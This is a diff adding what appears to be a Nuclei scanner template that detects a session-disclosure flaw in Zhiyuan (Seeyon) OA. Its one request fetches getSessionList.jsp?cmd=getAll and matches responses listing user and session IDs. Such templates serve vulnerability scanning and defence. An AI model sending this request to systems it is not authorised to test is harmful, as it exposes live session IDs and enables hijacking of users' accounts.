@@ -1,0 +1,25 @@
+id: zhiyuan-oa-session-leak
+info:
+  name: Zhiyuan OA Session Leak
+  severity: medium
+  tags:
+  - zhiyuan
+  - leak
+  - disclosure
+  - seeyon
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/yyoa/ext/https/getSessionList.jsp?cmd=getAll'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <usrID>
+    - <sessionID>
+  - type: status
+    status:
+    - 200
